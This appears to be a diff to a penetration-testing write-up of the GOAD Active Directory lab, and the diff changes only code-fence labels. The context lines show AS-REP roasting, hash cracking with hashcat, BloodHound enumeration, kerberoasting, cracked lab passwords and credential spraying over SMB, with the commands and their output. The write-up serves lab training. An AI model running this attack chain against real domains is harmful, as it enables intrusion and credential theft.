@@ -15,7 +15,7 @@ Throughout this attack phase, I'll be referencing [Orange Cyberdefense's Active 
 
 I start by blind-asrep roasting both domains with the user file we've created, and get a hit on brandon.stark
 
-```
+```console
 $ impacket-GetNPUsers north.sevenkingdoms.local/ -usersfile users.txt -format hashcat
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
@@ -35,11 +35,11 @@ $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL:417f55b857fbb55feda0d0347f
 
 We can then crack the hash with hashcat
 
-```
+```bash
 hashcat -m 18200 asrep-hash /usr/share/wordlists/rockyou.txt 
 ```
 
-```
+```text
 $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL:b3a4d503bf2196817e67349dfa4ebf75555a05280842efff3e9dc3f4446380fbebcfcf5c9a63289299a6e6479f498a2ae4bc77a1b4664480fafc64b8533bc5282672cf4d7e47c149b6e340d7ac5a599743e:iseedeadpeople
 
 Session..........: hashcat
@@ -54,15 +54,15 @@ Hash.Target......: $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOC...99743e
 
 Now that we have valid credentials, we can continue our enumeration of the `north.sevenkingdoms.local` domain. The simplest is to just run bloodhound for both domains
 
-```
+```bash
 bloodhound-python -d north.sevenkingdoms.local -u 'brandon.stark@north.sevenkingdoms.local' -p 'iseedeadpeople' -dc winterfell.north.sevenkingdoms.local -ns 192.168.56.11 -c all --zip
 ```
 
-```
+```bash
 bloodhound-python -d sevenkingdoms.local -u 'brandon.stark@north.sevenkingdoms.local' -p 'iseedeadpeople' -dc kingslanding.sevenkingdoms.local -ns 192.168.56.11 -c all --zip
 ```
 
-```
+```text
 INFO: BloodHound.py for BloodHound LEGACY (BloodHound 4.2 and 4.3)
 INFO: Found AD domain: north.sevenkingdoms.local
 WARNING: Could not find a global catalog server, assuming the primary DC
@@ -92,11 +92,11 @@ Now we can take the zip file outputted and put it into our GUI. We are looking f
 
 Since we have a valid user:password, we can try kerberoasting
 
-```
+```bash
 impacket-GetUserSPNs -request -dc-ip 192.168.56.11 north.sevenkingdoms.local/brandon.stark:iseedeadpeople
 ```
 
-```
+```text
 $krb5tgs$23$*sansa.stark$NORTH.SEVENKINGDOMS.LOCAL$north...$218e52a3182024f475432e716a193e913b9d9fc3dbef6da80ad10a97...
 $krb5tgs$23$*jon.snow$NORTH.SEVENKINGDOMS.LOCAL$north.se...$838b25f6377338665e36e38ee8628a5eff8815eda43f84529754898...
 $krb5tgs$23$*sql_svc$NORTH.SEVENKINGDOMS.LOCAL$north.sev...$ba6ed50cd62d7a0c150c8ed7ce1fa3280909f3b406498cbfea4092b...
@@ -105,7 +105,7 @@ $krb5tgs$23$*sql_svc$NORTH.SEVENKINGDOMS.LOCAL$north.sev...$ba6ed50cd62d7a0c150c
 Note that the hashes are all different, meaning they may be using a salt. 
 
 Cracking the passwords reveal the following
-```
+```text
 jon.snow:iknownothing
 sansa.stark:345ertdfg
 ```
@@ -116,7 +116,7 @@ sansa.stark:345ertdfg
 
 Now that we have some valid credentials I'll test for generic access to systems via smb, winrm and rdp using nxc
 
-```
+```console
 $ nxc smb 192.168.56.10 192.168.56.11 192.168.56.22 -u jon.snow -p iknownothing
 SMB  192.168.56.11  445  WINTERFELL    [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL)
 SMB  192.168.56.22  445  CASTELBLACK   [*] Windows 10 / Server 2019 Build 17763 x64 (name:CASTELBLACK)
